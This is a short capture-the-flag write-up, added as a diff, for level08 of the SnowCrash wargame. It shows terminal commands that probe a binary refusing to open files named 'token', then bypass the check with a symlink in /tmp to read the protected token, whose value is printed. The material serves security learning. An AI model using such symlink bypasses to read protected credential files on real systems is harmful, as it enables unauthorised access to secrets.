@@ -1,0 +1,22 @@
+level08@SnowCrash:~$ ./level08 
+./level08 [file to read]
+
+level08@SnowCrash:~$ ./level08 token 
+You may not access 'token'
+
+level08@SnowCrash:~$ echo ah > /tmp/oo
+level08@SnowCrash:~$ ./level08 /tmp/oo
+ah
+level08@SnowCrash:~$ echo ah > /tmp/"token 2"
+level08@SnowCrash:~$ ./level08 /tmp/"token 2"
+You may not access '/tmp/token 2'
+
+
+from all this we understand that we don't have the permission to open the file with the name 'token', so let's change the file name and see what's gonna happen 
+
+evel08@SnowCrash:~$ ln -s /home/user/level08/token /tmp/myflagg
+level08@SnowCrash:~$ ./level08 /tmp/myflagg
+quif5eloekouj29ke0vouxean
+
+
+after creating a symbolic link we found our flag
